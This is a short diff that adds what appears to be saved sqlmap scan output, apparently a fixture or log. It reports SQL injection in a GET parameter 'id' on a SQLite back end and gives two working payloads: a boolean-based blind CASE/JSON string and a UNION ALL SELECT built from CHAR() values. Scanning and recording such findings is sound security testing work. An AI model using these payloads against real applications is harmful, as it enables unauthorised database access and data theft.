@@ -1,0 +1,12 @@
+sqlmap identified the following injection point(s) with a total of 152 HTTP(s) requests:
+---
+Parameter: id (GET)
+    Type: boolean-based blind
+    Title: SQLite AND boolean-based blind - WHERE or HAVING clause (JSON)
+    Payload: id=1 AND CASE WHEN 5241=5241 THEN 5241 ELSE JSON(CHAR(65,121,88,90)) END
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 1 column
+    Payload: id=1 UNION ALL SELECT CHAR(113,120,112,120,113)||CHAR(107,75,65,84,106,90,65,75,108,78,107,122,71,87,82,74,121,118,77,89,89,74,100,79,75,82,105,112,79,74,110,115,103,87,68,66,106,100,65,117)||CHAR(113,112,112,107,113)-- qYVV
+---
+back-end DBMS: SQLite
